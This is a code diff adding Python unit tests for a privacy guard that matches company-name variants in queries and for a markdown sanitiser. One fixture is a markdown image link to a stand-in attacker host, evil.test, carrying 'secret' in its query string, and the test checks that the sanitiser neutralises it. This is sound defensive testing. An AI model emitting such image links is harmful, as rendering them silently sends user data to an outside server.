@@ -147,5 +147,28 @@ class Controls(unittest.TestCase):
         self.assertEqual(entry["why"], "Need adoption evidence")
 
 
+class SecurityReviewFixes(unittest.TestCase):
+    def guard(self, name):
+        profile = PROFILE.model_copy(update={"name": name})
+        return control.PrivacyGuard(profile, "")
+
+    def test_name_variants_are_caught(self):
+        g = self.guard("Acme Corp, Inc.")
+        for query in ("acme-corp layoffs", "AcmeCorp layoffs", "Acme  Corp layoffs", "acme inc pricing", "acme pricing"):
+            with self.subTest(query):
+                self.assertIsNotNone(g.check(query))
+        self.assertIsNone(g.check("academic acmes research"))  # Words, not letters inside words
+        self.assertIsNotNone(self.guard("Armatech Associates").check("armatech drones"))
+        self.assertIsNone(self.guard("Armatech Associates").check("armature repair"))
+
+    def test_markdown_images_are_neutralized(self):
+        from box3_advisor import ui
+
+        text = ui.md("Costs $5 ![x](https://evil.test/?d=secret)\n[ref]: https://evil.test/img.png")
+        self.assertNotIn("![", text)
+        self.assertIn("\\$5", text)
+        self.assertIn("\\[ref]:", text)
+
+
 if __name__ == "__main__":
     unittest.main()
